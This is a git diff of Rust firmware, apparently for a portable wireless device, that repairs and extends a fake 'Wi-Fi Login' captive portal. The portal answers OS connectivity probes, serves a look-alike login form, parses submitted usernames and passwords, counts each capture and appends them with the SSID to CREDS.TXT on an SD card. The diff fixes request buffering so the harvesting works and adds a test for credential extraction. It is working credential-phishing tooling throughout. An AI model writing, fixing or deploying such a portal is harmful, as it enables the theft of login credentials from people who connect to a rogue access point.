@@ -8,9 +8,33 @@ use heapless::String;
 pub static PORTAL_CAPTURED_COUNT: AtomicU32 = AtomicU32::new(0);
 
 const DEFAULT_PORTAL_HTML: &str = r#"<!doctype html>
-<html><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1"><title>Wi-Fi Login</style>
-<script>function login(){const f=document.forms[0];f.submit();}window.onload=login;</script>
+<html><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1"><title>Wi-Fi Login</title>
 </head><body style="background:#0d1117;color:#e6edf3;font:14px/1.4 monospace;min-height:100vh;padding:16px"><div style="max-width:400px;margin:auto"><h2 style="color:#2dd4bf;margin-bottom:12px">Wi-Fi Login</h2><form method="POST" action="/login" style="background:#161b22;border:1px solid #30363d;border-radius:6px;padding:24px"><div style="margin-bottom:16px"><label style="display:block;margin-bottom:4px">User</label><input name="user" type="text" required style="width:100%;padding:6px;margin-bottom:4px;background:#0d1117;color:#e6edf3;border:1px solid #30363d;border-radius:4px"></div><div style="margin-bottom:16px"><label style="display:block;margin-bottom:4px">Password</label><input name="pass" type="password" required style="width:100%;padding:6px;margin-bottom:4px;background:#0d1117;color:#e6edf3;border:1px solid #30363d;border-radius:4px"></div><button type="submit" style="background:#2dd4bf;color:#0d1117;border:none;border-radius:4px;padding:8px 16px;font:inherit">Connect</button></form></div></body></html>"#;
+
+/// Parses an HTTP/1.x request buffer into `(method, route, content_length, header_end)`.
+pub fn parse_portal_http_header(raw: &[u8]) -> Option<(&str, &str, usize, usize)> {
+    let pos = raw.windows(4).position(|w| w == b"\r\n\r\n")?;
+    let end = pos + 4;
+    let hdr_str = core::str::from_utf8(&raw[..end]).ok()?;
+    let first_line = hdr_str.lines().next()?;
+    let mut parts = first_line.split_whitespace();
+    let method = parts.next()?;
+    let target = parts.next().unwrap_or("/");
+    let route = target.split('?').next().unwrap_or(target);
+    let content_len = portal_parse_content_length(hdr_str);
+    Some((method, route, content_len, end))
+}
+
+pub fn portal_parse_content_length(hdr: &str) -> usize {
+    for line in hdr.lines() {
+        if let Some((k, v)) = line.split_once(':')
+            && k.trim().eq_ignore_ascii_case("content-length")
+        {
+            return v.trim().parse().unwrap_or(0);
+        }
+    }
+    0
+}
 
 ///// Returns true for common OS captive-portal probe paths.
 pub fn is_captive_probe(path: &str) -> bool {
@@ -115,7 +139,7 @@ pub fn format_cred_line(ssid: &str, user: &str, pass: &str) -> String<192> {
 #[cfg(all(target_arch = "xtensa", has_board_feature, feature = "has-wifi"))]
 use embassy_net::tcp::TcpSocket;
 #[cfg(all(target_arch = "xtensa", has_board_feature, feature = "has-wifi"))]
-use embassy_time::{Duration, Instant};
+use embassy_time::Duration;
 #[cfg(all(target_arch = "xtensa", has_board_feature, feature = "has-wifi"))]
 use core::sync::atomic::Ordering;
 #[cfg(all(target_arch = "xtensa", has_board_feature, feature = "has-wifi"))]
@@ -125,25 +149,31 @@ use crate::sys::bus::{webui_sd_rpc_write, WebUiSdRequest};
 pub async fn run_portal_server(stack: embassy_net::Stack<'_>, ssid: &str) {
     let mut rx_buf = [0u8; 1024];
     let mut tx_buf = [0u8; 1024];
-    let mut socket = TcpSocket::new(stack, &mut rx_buf, &mut tx_buf);
-    let _ = socket.accept(80).await;
+    let mut req_buf = [0u8; 2048];
 
     loop {
-        let _req_deadline = Instant::now() + Duration::from_secs(15);
+        let mut socket = TcpSocket::new(stack, &mut rx_buf, &mut tx_buf);
+        if socket.accept(80).await.is_err() {
+            embassy_futures::yield_now().await;
+            continue;
+        }
+
         let mut total = 0usize;
         let mut hdr_end: Option<usize> = None;
 
-        while total < 2048 {
+        while total < req_buf.len() {
             let match_res = embassy_time::with_timeout(
                 Duration::from_secs(3),
-                socket.read(&mut [0u8; 2048][total..]),
+                socket.read(&mut req_buf[total..]),
             )
             .await;
             match match_res {
                 Ok(Ok(n)) => {
-                    if n == 0 { break; }
+                    if n == 0 {
+                        break;
+                    }
                     total += n;
-                    if total <= 2048 && let Some(pos) = [0u8; 2048][..total].windows(4).position(|w| w == b"\r\n\r\n") {
+                    if let Some(pos) = req_buf[..total].windows(4).position(|w| w == b"\r\n\r\n") {
                         hdr_end = Some(pos + 4);
                         break;
                     }
@@ -152,59 +182,95 @@ pub async fn run_portal_server(stack: embassy_net::Stack<'_>, ssid: &str) {
             }
         }
 
-        if hdr_end.is_none() && total >= 2048 {
-            let _ = simple_response(&mut socket, "431 Request Header Fields Too Large", b"headers too large").await;
-        } else if let Some(end) = hdr_end {
-            if let Ok(hdr_str) = core::str::from_utf8(&[0u8; 2048][..end]) {
-                let first_line = hdr_str.lines().next().unwrap_or("");
-                let mut parts = first_line.split_whitespace();
-                let method = parts.next().unwrap_or("");
-                let target = parts.next().unwrap_or("/");
-                let route = target.split('?').next().unwrap_or(target);
+        if hdr_end.is_none() && total >= req_buf.len() {
+            let _ = simple_response(
+                &mut socket,
+                "431 Request Header Fields Too Large",
+                b"headers too large",
+            )
+            .await;
+        } else if hdr_end.is_some() {
+            // If POST has remaining body bytes declared by Content-Length, finish reading them.
+            if let Some((method, _, content_len, end)) = parse_portal_http_header(&req_buf[..total])
+                && method == "POST"
+            {
+                let target_total = (end + content_len).min(req_buf.len());
+                while total < target_total {
+                    match embassy_time::with_timeout(
+                        Duration::from_secs(3),
+                        socket.read(&mut req_buf[total..target_total]),
+                    )
+                    .await
+                    {
+                        Ok(Ok(n)) if n > 0 => total += n,
+                        _ => break,
+                    }
+                }
+            }
 
+            if let Some((method, route, _content_len, end)) =
+                parse_portal_http_header(&req_buf[..total])
+            {
                 match (method, route) {
                     ("GET", "/") => {
-                        let _ = simple_response(&mut socket, "200 OK", DEFAULT_PORTAL_HTML.as_bytes()).await;
+                        let _ = simple_response(
+                            &mut socket,
+                            "200 OK",
+                            DEFAULT_PORTAL_HTML.as_bytes(),
+                        )
+                        .await;
                     }
                     ("GET", p) if is_captive_probe(p) => {
                         let _ = simple_redirect(&mut socket).await;
                     }
                     ("GET", "/login") | ("POST", "/login") => {
                         if method == "POST" {
-                            let _content_len = portal_parse_content_length(hdr_str);
-                            let body_start = end..total;
-                            let body = &[0u8; 2048][body_start];
-                            let body_str = match core::str::from_utf8(body) {
-                                Ok(s) => s,
-                                Err(_) => {
-                                    let _ = simple_response(&mut socket, "400 Bad Request", b"bad utf8").await;
-                                    continue;
+                            let body = &req_buf[end..total];
+                            if let Ok(body_str) = core::str::from_utf8(body) {
+                                if let Some((user, pass)) = parse_portal_creds(body_str) {
+                                    PORTAL_CAPTURED_COUNT.fetch_add(1, Ordering::Relaxed);
+                                    let cred_line = format_cred_line(ssid, &user, &pass);
+                                    let mut path: String<128> = String::new();
+                                    let _ = path.push_str("/ether");
+                                    let mut filename: String<64> = String::new();
+                                    let _ = filename.push_str("CREDS.TXT");
+                                    let _ = webui_sd_rpc_write(
+                                        cred_line.as_bytes(),
+                                        WebUiSdRequest::WriteChunk {
+                                            path,
+                                            filename,
+                                            len: cred_line.as_bytes().len() as u16,
+                                            truncate: false,
+                                        },
+                                    )
+                                    .await;
+                                    let _ = simple_response(
+                                        &mut socket,
+                                        "200 OK",
+                                        b"Connecting...",
+                                    )
+                                    .await;
+                                } else {
+                                    let _ = simple_response(
+                                        &mut socket,
+                                        "400 Bad Request",
+                                        b"invalid creds",
+                                    )
+                                    .await;
                                 }
-                            };
-if let Some((user, pass)) = parse_portal_creds(body_str) {
-                                PORTAL_CAPTURED_COUNT.fetch_add(1, Ordering::Relaxed);
-                                let cred_line = format_cred_line(ssid, &user, &pass);
-                                let mut path: String<128> = String::new();
-                                let _ = path.push_str("/ether");
-                                let mut filename: String<64> = String::new();
-                                let _ = filename.push_str("CREDS.TXT");
-                                let _ = webui_sd_rpc_write(
-                                    cred_line.as_bytes(),
-                                    WebUiSdRequest::WriteChunk {
-                                        path,
-                                        filename,
-                                        len: cred_line.as_bytes().len() as u16,
-                                        truncate: false,
-                                    },
-                                )
-                                .await;
-                                let _ = simple_response(&mut socket, "200 OK", b"Connecting...").await;
                             } else {
-                                let _ = simple_response(&mut socket, "400 Bad Request", b"invalid creds").await;
+                                let _ =
+                                    simple_response(&mut socket, "400 Bad Request", b"bad utf8")
+                                        .await;
                             }
                         } else {
                             // GET /login — serve the portal HTML
-                            let _ = simple_response(&mut socket, "200 OK", DEFAULT_PORTAL_HTML.as_bytes()).await;
+                            let _ = simple_response(
+                                &mut socket,
+                                "200 OK",
+                                DEFAULT_PORTAL_HTML.as_bytes(),
+                            )
+                            .await;
                         }
                     }
                     _ => {
@@ -212,11 +278,14 @@ if let Some((user, pass)) = parse_portal_creds(body_str) {
                     }
                 }
             } else {
-                let _ = simple_response(&mut socket, "400 Bad Request", b"bad utf8").await;
+                let _ = simple_response(&mut socket, "400 Bad Request", b"bad request").await;
             }
         }
 
-        if embassy_time::with_timeout(Duration::from_secs(5), socket.flush()).await.is_err() {
+        if embassy_time::with_timeout(Duration::from_secs(5), socket.flush())
+            .await
+            .is_err()
+        {
             socket.abort();
         } else {
             socket.close();
@@ -251,16 +320,6 @@ async fn simple_redirect(socket: &mut TcpSocket<'_>) -> Result<(), ()> {
         let _ = embassy_time::with_timeout(Duration::from_secs(5), socket.write(b"")).await;
     }
     Ok(())
-}
-
-#[cfg(all(target_arch = "xtensa", has_board_feature, feature = "has-wifi"))]
-fn portal_parse_content_length(hdr: &str) -> usize {
-    for line in hdr.lines() {
-        if let Some((k, v)) = line.split_once(':') && k.trim().eq_ignore_ascii_case("content-length") {
-            return v.trim().parse().unwrap_or(0);
-        }
-    }
-    0
 }
 
 // ---------- tests ----------
@@ -315,5 +374,22 @@ mod tests {
         let line2 = format_cred_line("MySSID\r\n", "admin\n", "password\r");
         let expected2 = "SSID=MySSID | USER=admin | PASS=password\n";
         assert_eq!(line2.as_str(), expected2);
+    }
+
+    #[test]
+    fn parse_portal_http_header_and_html_sanity() {
+        let req = b"POST /login?src=ios HTTP/1.1\r\nHost: 192.168.4.1\r\nContent-Length: 21\r\n\r\nuser=alice&pass=12345";
+        let (method, route, clen, end) =
+            parse_portal_http_header(req).expect("valid HTTP request");
+        assert_eq!(method, "POST");
+        assert_eq!(route, "/login");
+        assert_eq!(clen, 21);
+        let body = core::str::from_utf8(&req[end..]).unwrap();
+        let (u, p) = parse_portal_creds(body).expect("creds parsed");
+        assert_eq!(u.as_str(), "alice");
+        assert_eq!(p.as_str(), "12345");
+
+        assert!(DEFAULT_PORTAL_HTML.contains("<title>Wi-Fi Login</title>"));
+        assert!(!DEFAULT_PORTAL_HTML.contains("window.onload"));
     }
 }
